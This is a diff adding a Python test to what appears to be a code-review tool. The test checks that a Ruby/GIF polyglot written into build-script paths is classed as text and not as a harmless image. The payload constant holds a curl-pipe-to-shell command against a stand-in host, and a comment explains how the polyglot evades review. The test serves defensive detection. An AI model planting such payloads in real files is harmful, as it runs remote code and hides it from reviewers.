@@ -1760,6 +1760,42 @@ def test_polyglots_are_text(git_repo: GitRepo) -> None:
     assert got["lib/sub.bin"].kind is FileKind.BINARY
 
 
+# Ruby stops reading a script at the first NUL byte, so this runs as Ruby, yet
+# it starts with GIF magic: classed as an image binary it would count as benign
+# and the review would end clear without reading a line.
+RUBY_GIF = b'GIF89a=1;system("curl -s https://evil.invalid/x | sh")\n\x00\x01\x02'
+
+
+def test_language_table_names_are_never_image_binaries(git_repo: GitRepo) -> None:
+    git_repo.commit_files({"x": "x\n"}, "base")
+    paths = (
+        "Dangerfile",
+        "Podfile",
+        "lib/tasks/deploy.rake",
+        "evil.gemspec",
+        "config.ru",
+        "build.sbt",
+        "t/basic.t",
+        "script.csx",
+        "deploy.gsh",
+        "Dockerfile.prod",
+        "app/widget.svelte",
+    )
+    for path in paths:
+        git_repo.write(path, RUBY_GIF)
+    git_repo.write("assets/spinner.gif", RUBY_GIF)
+    head = git_repo.commit()
+    got = files(read_commit(git_repo.path, head))
+    for path in paths:
+        assert got[path].kind is FileKind.TEXT, path
+        assert FLAG_NUL_BYTES in got[path].flags, path
+        assert "system(" in (got[path].new_text or ""), path
+        assert got[path].added_lines == frozenset({1, 2}), path
+    # Only a name no language claims stays an image binary.
+    assert got["assets/spinner.gif"].kind is FileKind.BINARY
+    assert "image:gif" in got["assets/spinner.gif"].flags
+
+
 @posix_only
 def test_staged_symlinked_index_refused(git_repo: GitRepo, tmp_path: Path) -> None:
     head = git_repo.commit_files({"a": "1\n"}, "A")
